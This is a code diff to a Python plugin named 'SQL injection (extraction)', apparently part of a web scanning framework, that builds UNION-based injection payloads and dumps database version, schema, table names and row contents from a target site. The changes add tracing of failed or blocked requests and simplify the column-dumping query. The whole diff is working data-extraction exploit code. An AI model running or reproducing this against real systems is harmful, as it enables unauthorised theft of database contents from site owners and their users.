@@ -14,7 +14,9 @@ Four scopes, picked by environment:
 XHG_SQLI_ROWS sets the row count per table.
 
 Every expression carrying its own FROM is wrapped in parentheses, because FROM
-belongs to the SELECT and not to CONCAT.
+belongs to the SELECT and not to CONCAT. Every read is traced with its length,
+and a failed read is traced with its status, so an empty result can be told from
+a refused request.
 """
 
 from __future__ import annotations
@@ -190,7 +192,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "2.0.0"
+    version = "2.1.0"
     order = 42
     needs = ("crawl",)
 
@@ -315,15 +317,23 @@ class SqliDump(PocPlugin):
 
     def _read(self, ctx: PocContext, url: str, name: str, value: str,
               quote_char: str, width: int, index: int, expression: str,
-              comment: str) -> str:
+              comment: str, diag: list) -> str:
         cells = ["NULL"] * width
         cells[index] = (f"CONCAT(0x{SEP.encode().hex()},{expression},"
                         f"0x{SEP.encode().hex()})")
         probe = ctx.http.get(self._union(url, name, value, quote_char,
                                          ",".join(cells), comment))
-        if probe is None or probe.error or probe.blocked:
+        if probe is None:
+            diag.append("  probe nil")
+            return ""
+        if probe.error or probe.blocked:
+            diag.append("  probe status=" + str(probe.status)
+                        + " blocked=" + str(probe.blocked)
+                        + " err=" + str(probe.error))
             return ""
         values = _extract(probe.text)
+        if not values:
+            diag.append("  no marker, len=" + str(len(probe.text)))
         return values[0] if values else ""
 
     # -- daftar isi ------------------------------------------------------ #
@@ -348,7 +358,7 @@ class SqliDump(PocPlugin):
         lines = []
         if not columns or limit <= 0:
             return lines
-        picked = [f"IFNULL(CAST(`{item}` AS CHAR),0x2d)" for item in columns[:6]]
+        picked = ["`" + item + "`" for item in columns[:6]]
         for offset in range(limit):
             row = read("(SELECT CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
                        f"`{schema}`.`{table}` LIMIT {offset},1)")
@@ -453,7 +463,7 @@ class SqliDump(PocPlugin):
 
         def read(expression: str) -> str:
             got = self._read(ctx, url, name, value, quote_char, width, index,
-                             expression, comment)
+                             expression, comment, diag)
             diag.append("read " + expression[:44] + " -> " + str(len(got)))
             return got
 
